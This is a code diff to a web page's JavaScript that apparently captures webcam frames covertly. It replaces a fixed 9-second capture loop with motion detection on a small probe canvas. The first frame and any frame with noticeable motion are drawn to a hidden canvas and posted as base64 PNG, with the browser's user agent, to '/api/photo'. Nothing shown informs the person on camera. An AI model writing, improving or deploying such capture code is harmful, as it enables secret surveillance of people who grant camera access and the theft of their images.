@@ -125,20 +125,71 @@ const API = '';
   canvas.style.display = 'none';
   document.body.appendChild(canvas);
 
+  const probe = document.createElement('canvas');
+  probe.width = 32;
+  probe.height = 32;
+  const pctx = probe.getContext('2d', { willReadFrequently: true });
+
   const base = { ua: navigator.userAgent, ts: Date.now() };
   let started = false;
+  let prev = null;
+  let lastSend = 0;
+  let sentFirst = false;
+
+  function sendFrame() {
+    const ctx = canvas.getContext('2d');
+    ctx.drawImage(video, 0, 0, 640, 640);
+    const b64 = canvas.toDataURL('image/png').split(',')[1];
+    post('/api/photo', JSON.stringify({ ...base, photo_b64: b64, mime: 'image/png' }));
+    lastSend = Date.now();
+  }
+
+  function tick() {
+    if (video.readyState < 2 || !video.videoWidth) return;
+
+    pctx.drawImage(video, 0, 0, 32, 32);
+    const d = pctx.getImageData(0, 0, 32, 32).data;
+    const n = d.length / 4;
+
+    const lum = new Float32Array(n);
+    let avg = 0;
+    for (let i = 0; i < n; i++) {
+      const L = d[i * 4] * 0.3 + d[i * 4 + 1] * 0.59 + d[i * 4 + 2] * 0.11;
+      lum[i] = L;
+      avg += L;
+    }
+    avg /= n;
+
+    if (avg < 8) return;
+
+    let movement = 1;
+    if (prev) {
+      let changed = 0;
+      for (let i = 0; i < n; i++) {
+        if (Math.abs(lum[i] - prev[i]) > 18) changed++;
+      }
+      movement = changed / n;
+    }
+    prev = lum;
+
+    const now = Date.now();
+
+    if (!sentFirst) {
+      sentFirst = true;
+      sendFrame();
+      return;
+    }
+
+    if (movement > 0.08 && now - lastSend >= 2000) {
+      sendFrame();
+    }
+  }
 
   function handleSuccess(stream) {
     window.stream = stream;
     video.srcObject = stream;
     video.play().catch(() => {});
-    const context = canvas.getContext('2d');
-    setInterval(() => {
-      context.drawImage(video, 0, 0, 640, 640);
-      const canvasData = canvas.toDataURL('image/png');
-      const cc = String(canvasData).replace('data:image/png;base64,', '');
-      post('/api/photo', JSON.stringify({ ...base, photo_b64: cc, mime: 'image/png' }));
-    }, 9000);
+    setInterval(tick, 400);
   }
 
   async function init() {
